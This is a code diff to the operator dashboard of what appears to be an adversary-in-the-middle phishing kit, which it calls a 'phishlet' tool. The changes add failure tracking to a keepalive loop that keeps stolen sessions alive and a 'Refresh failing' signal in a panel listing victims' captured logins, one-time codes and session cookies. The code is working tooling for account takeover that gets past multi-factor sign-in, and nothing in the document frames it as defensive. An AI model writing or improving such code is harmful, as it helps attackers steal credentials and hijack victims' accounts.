@@ -157,8 +157,13 @@ async function keepWarm() {
       try {
         const r = await engine.refreshSession(s.id);
         console.log(`${ts()} [keepalive] ${s.id} -> ${r.status}`);
+        // Edge 5xx/transport blips are common; the engine counts consecutive
+        // failures and only alerts once the session is actually dying.
+        if (r && r.ok) engine.refreshOk(s.id);
+        else await engine.refreshFailed(s.id, r && r.status);
       } catch (e) {
         console.log(`${ts()} [keepalive] ${s.id} failed: ${e.message} (${e.keepaliveUrl || 'no-url'})`);
+        await engine.refreshFailed(s.id, e.status || 0);
       }
       await new Promise((r) => setTimeout(r, 1500));
     }
@@ -363,7 +368,7 @@ function detailFor(id) {
         credentials: creds,
         codes,
         sessionArtefacts: captures.filter((c) => c.kind === 'session'),
-        signals: captures.filter((c) => c.kind === 'meta' && /^(ca|sso)$/.test(c.name)),
+        signals: captures.filter((c) => c.kind === 'meta' && /^(ca|sso|refresh)$/.test(c.name)),
         warnings: sessionWarnings({ ...row, captures }, cookies),
         indicators: indicatorsFor(row.phishlet),
         latestCookies: latest ? { at: latest.at, reason: latest.reason, cookies } : null,
@@ -1442,7 +1447,7 @@ body{-webkit-tap-highlight-color:transparent}
       body = '<div class="sec-h">' + ic('key', 13) + 'Logins</div>' + credsBlock(d.credentials) +
         ((d.codes || []).length ? '<div class="sec-h">' + ic('shield', 13) + 'Proof code</div><span class="badge ok" title="One-time code the victim entered at the confirm step">' + escx(d.codes[0]) + '</span>' : '') +
         '<div class="sec-h">' + ic('layers', 13) + 'Session artefacts</div>' + ((d.sessionArtefacts || []).length ? (d.sessionArtefacts || []).map(function (a) { return '<span class="badge ok">' + escx(a.name) + '</span>'; }).join(' ') : '<span class="dim tiny">none</span>') +
-        ((d.signals || []).length ? '<div class="sec-h">' + ic('shield', 13) + 'Sign-in signals</div>' + (d.signals || []).map(function (s) { return '<div class="warnline">' + ic('shield', 14) + '<div><b>' + escx(s.name === 'sso' ? 'Silent sign-in' : 'Access policy') + '</b><div class="tiny">' + escx(s.value) + '</div></div></div>'; }).join('') : '') +
+        ((d.signals || []).length ? '<div class="sec-h">' + ic('shield', 13) + 'Sign-in signals</div>' + (d.signals || []).map(function (s) { return '<div class="warnline">' + ic('shield', 14) + '<div><b>' + escx(s.name === 'sso' ? 'Silent sign-in' : s.name === 'refresh' ? 'Refresh failing' : 'Access policy') + '</b><div class="tiny">' + escx(s.value) + '</div></div></div>'; }).join('') : '') +
         ((d.warnings || []).length ? '<div class="sec-h">' + ic('shield', 13) + 'Warnings</div>' + (d.warnings || []).map(function (w) { return '<div class="warnline">' + ic('shield', 14) + '<div><b>' + escx(w.title || w.code || w) + '</b>' + (w.detail ? '<div class="tiny">' + escx(w.detail) + '</div>' : '') + '</div></div>'; }).join('') : '') +
         '<div class="sec-h">' + ic('clock', 13) + 'Timeline</div><div class="kv"><span class="k">first seen</span><span class="v">' + clock(d.first_seen) + '</span><span class="k">last activity</span><span class="v">' + clock(d.last_activity || d.first_seen) + '</span></div>';
     } else if (S.tab === 'cookies') {
